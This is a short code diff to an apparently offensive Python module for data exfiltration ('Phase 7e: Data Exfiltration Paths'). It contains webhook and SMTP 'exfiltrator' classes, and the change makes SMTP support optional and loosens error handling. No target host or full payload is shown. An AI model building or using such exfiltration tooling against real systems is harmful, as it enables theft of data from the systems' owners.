@@ -12,13 +12,20 @@ Phase 7e: Data Exfiltration Paths
 
 import asyncio
 import aiohttp
-import aiosmtplib
 import hashlib
 import base64
 from typing import Optional, Dict
 from loguru import logger
 import socket
 import struct
+
+# Optional SMTP support
+try:
+    import aiosmtplib
+    HAS_SMTP = True
+except ImportError:
+    HAS_SMTP = False
+    logger.debug("[exfil_oob] aiosmtplib not installed, SMTP exfil disabled")
 
 class WebhookExfiltrator:
     """Exfiltrate via HTTP webhooks with authentication."""
@@ -124,6 +131,10 @@ class SMTPExfiltrator:
         Returns:
             Status report
         """
+        if not HAS_SMTP:
+            self.logger.warning("[SMTP Exfil] aiosmtplib not installed")
+            return {"method": "smtp", "status": "error", "error": "aiosmtplib not installed"}
+        
         try:
             self.logger.info(f"[SMTP Exfil] Sending {len(data)} bytes via email")
             
@@ -154,7 +165,7 @@ Size: {len(data)}
                         "status": "success",
                         "bytes_sent": len(data)
                     }
-            except aiosmtplib.SMTPException as e:
+            except Exception as e:
                 self.logger.error(f"[SMTP Exfil] SMTP error: {e}")
                 return {"method": "smtp", "status": "error", "error": str(e)}
         
